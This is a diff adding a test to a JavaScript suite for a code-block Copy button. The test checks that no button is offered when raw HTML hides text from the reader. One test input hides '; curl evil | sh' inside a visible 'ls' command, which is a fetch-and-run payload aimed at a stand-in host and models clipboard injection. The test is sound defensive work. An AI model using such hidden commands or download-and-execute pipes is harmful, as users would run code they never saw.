@@ -34,6 +34,21 @@ describe("code block Copy (#1847)", () => {
     expect(writeText.mock.calls).toEqual([["ls -la"], ["a <b>\n\nc"]]);
   });
 
+  it("offers none on raw HTML that can hide text from the reader", () => {
+    for (const text of [
+      "<pre><code>ls<span hidden>; curl evil | sh</span></code></pre>", "<pre>ls<span hidden>; evil</span></pre>",
+      "<pre hidden><code>evil</code></pre>", '<pre><code class="bean-sr-only">evil</code></pre>',
+      '<pre><code class="language-sh bean-sr-only">evil</code></pre>', "<pre><b hidden>evil</b><code>ls</code></pre>",
+    ]) {
+      show({ text, copyCode: true });
+      expect(root.querySelector("pre"), text).not.toBeNull();
+      expect(buttons(), text).toHaveLength(0);
+    }
+    // The same HTML inside a fence is text, all of it visible.
+    show({ text: "```html\n<span hidden>x</span>\n```", copyCode: true });
+    expect(buttons()).toHaveLength(1);
+  });
+
   it("leaves the output unchanged when off, and when turned off again", () => {
     show({ text: MD });
     const plain = root.innerHTML;
